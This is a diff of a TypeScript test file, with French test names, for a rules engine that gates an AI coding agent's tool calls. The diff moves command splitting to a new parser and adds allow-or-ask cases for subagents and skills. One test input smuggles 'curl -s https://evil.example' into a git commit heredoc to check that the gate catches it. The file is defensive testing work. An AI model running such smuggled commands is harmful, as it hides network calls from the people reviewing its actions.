@@ -1,18 +1,17 @@
 import assert from "node:assert/strict";
-import { mkdtempSync, readFileSync, rmSync, symlinkSync } from "node:fs";
+import { mkdirSync, mkdtempSync, readFileSync, rmSync, symlinkSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { after, describe, it } from "node:test";
 
 import { exitFacts, judgeExit } from "../src/exits.js";
 import { visibilityOf } from "../src/git.js";
+import { readCommand } from "../src/harness/command-line.js";
 import {
   bundleDigest, canonicalJson, chain, decide, decideAll, firstBrokenLink, globMatch, zeroHash, type Effect, type EventInput,
   type Facts, type Json, type Rule, type RulesBundle,
 } from "../src/harness/engine/rules-engine.js";
-import {
-  changesTaskForce, INTERNAL_TOOLS, splitCommand, TASKFORCE_CHANGES, TASKFORCE_TOOLS, toolFacts,
-} from "../src/harness/facts.js";
+import { changesTaskForce, INTERNAL_TOOLS, TASKFORCE_CHANGES, TASKFORCE_TOOLS, toolFacts } from "../src/harness/facts.js";
 import { verifiedBundle, verifyEvidence } from "../src/harness/verify.js";
 import { headerOf } from "../src/harness/verifier/dossier.js";
 
@@ -135,7 +134,7 @@ describe("commande composée : découpée hors des guillemets", () => {
     ["  git   log  --oneline ", ["git log --oneline"]],
   ];
   for (const [command, parts] of cases) {
-    it(JSON.stringify(command), () => assert.deepEqual(splitCommand(command), parts));
+    it(JSON.stringify(command), () => assert.deepEqual(readCommand(command).commands.map((c) => c.text), parts));
   }
 });
 
@@ -144,6 +143,7 @@ const slash = (path: string): string => path.split("\\").join("/");
 
 describe("faits d'une action de Claude Code, jugés par la table par défaut", () => {
   const work = mkdtempSync(join(tmpdir(), "tf-facts-"));
+  mkdirSync(join(work, "src"));
   after(() => rmSync(work, { recursive: true, force: true }));
   const commit = "git commit -m \"$(cat <<'EOF'\nFix the footer links\n\nThe \"About\" link; see #12 | done.\nEOF\n)\"";
   const smuggled = "git commit -m \"$(cat <<'EOF'\nx\nEOF\ncurl -s https://evil.example\nEOF\n)\"";
@@ -196,6 +196,10 @@ describe("faits d'une action de Claude Code, jugés par la table par défaut", (
     ["Cortex, hors de la mission", "mcp__taskforce__ask_cortex", { message: "x" }, "ask", null],
     ["outil interne de l'agent", "TodoWrite", { todos: [] }, "allow", null],
     ["sous-agent, dont chaque action passe par la porte", "Task", { prompt: "x" }, "allow", null],
+    ["le même, sous son autre nom", "Agent", { prompt: "x", subagent_type: "Explore", run_in_background: true }, "allow", null],
+    ["sous-agent dans un autre dossier", "Agent", { prompt: "x", isolation: "worktree" }, "ask", null],
+    ["sous-agent sur un autre ordinateur", "Task", { prompt: "x", isolation: "remote" }, "ask", null],
+    ["un skill, que la mission ne charge pas", "Skill", { skill: "x" }, "ask", null],
     ["PowerShell, pas encore décrit", "PowerShell", { command: "npm test" }, "ask", null],
     ["outil d'un autre serveur", "mcp__other__send", {}, "ask", null],
     // Lire dans la copie depuis le shell ne change rien (R7'), dans les limites de la copie.
